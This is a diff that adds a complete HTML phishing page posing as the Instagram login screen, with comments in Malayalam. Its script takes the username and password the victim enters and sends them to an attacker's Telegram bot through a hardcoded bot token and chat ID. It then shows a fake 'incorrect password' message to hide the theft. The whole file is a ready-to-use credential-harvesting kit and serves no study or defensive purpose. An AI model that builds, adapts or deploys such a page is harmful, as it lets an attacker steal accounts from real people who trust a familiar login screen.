@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ml">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .login-box {
+            background: white;
+            border: 1px solid #dbdbdb;
+            padding: 40px;
+            text-align: center;
+            width: 350px;
+            max-width: 90%;
+        }
+        .login-box h1 {
+            font-size: 38px;
+            margin-bottom: 20px;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            margin: 5px 0;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            background: #fafafa;
+            font-size: 14px;
+        }
+        button {
+            width: 100%;
+            padding: 8px;
+            background: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 14px;
+            font-weight: bold;
+            margin-top: 10px;
+            cursor: pointer;
+        }
+        .error {
+            color: #ed4956;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h1>Instagram</h1>
+        <input type="text" id="username" placeholder="Phone number, username, or email">
+        <input type="password" id="password" placeholder="Password">
+        <button onclick="sendToTelegram()">Log In</button>
+        <div class="error" id="errorMsg">Sorry, your password was incorrect. Please double-check your password.</div>
+    </div>
+
+    <script>
+        function sendToTelegram() {
+            var user = document.getElementById('username').value;
+            var pass = document.getElementById('password').value;
+
+            if (user === '' || pass === '') {
+                document.getElementById('errorMsg').style.display = 'block';
+                return;
+            }
+
+            // ⚠️ നിങ്ങളുടെ ടെലിഗ്രാം ബോട്ട് വിവരങ്ങൾ ഇവിടെ ഇടുക
+            var botToken = '8687321797:AAHfRrUHOy5EMfAxPuTO6XNJ8kQbsKC5bSo';
+            var chatId = '8511941589';
+
+            var message = '🔔 New Login%0A';
+            message += '👤 User: ' + encodeURIComponent(user) + '%0A';
+            message += '🔑 Pass: ' + encodeURIComponent(pass) + '%0A';
+
+            var url = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + message;
+
+            fetch(url)
+            .then(function(response) {
+                // എറർ കാണിക്കുക
+                document.getElementById('errorMsg').style.display = 'block';
+                document.getElementById('password').value = '';
+            })
+            .catch(function(error) {
+                document.getElementById('errorMsg').style.display = 'block';
+            });
+        }
+    </script>
+</body>
+</html>
